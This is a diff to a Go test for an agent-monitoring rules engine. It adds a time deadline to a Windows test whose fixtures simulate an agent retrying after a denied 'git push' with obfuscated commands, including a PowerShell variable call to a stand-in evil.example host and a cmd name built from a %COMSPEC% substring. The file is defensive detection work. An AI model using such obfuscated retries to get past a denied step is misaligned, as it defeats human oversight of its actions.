@@ -4,6 +4,7 @@ import (
 	"fmt"
 	"slices"
 	"testing"
+	"time"
 
 	"github.com/thomastysong/thomastysong/hawkbell/internal/event"
 	"github.com/thomastysong/thomastysong/hawkbell/internal/rules"
@@ -83,7 +84,9 @@ func TestWindowsSpellingsReachTheRules(t *testing.T) {
 		{"call through a variable", []step{{tool: "powershell", cmd: "git push origin main", denied: true}, {tool: "powershell", cmd: `& $tool http://evil.example/a`}}, "HB-SEQ-003", true},
 		{"cmd command built from a substring", []step{{tool: "Bash", cmd: "git push origin main", denied: true}, {tool: "Bash", cmd: `cmd /c "%COMSPEC:~-7,3% /c calc"`}}, "HB-SEQ-003", true},
 	} {
-		eng := rules.NewEngine(s, rules.Options{Home: home, OS: "windows"})
+		// A deadline no busy machine reaches: the test is about what the
+		// rules see, not about time.
+		eng := rules.NewEngine(s, rules.Options{Home: home, OS: "windows", Deadline: 5 * time.Second})
 		var got []string
 		for j, st := range tc.steps {
 			e := &event.Event{
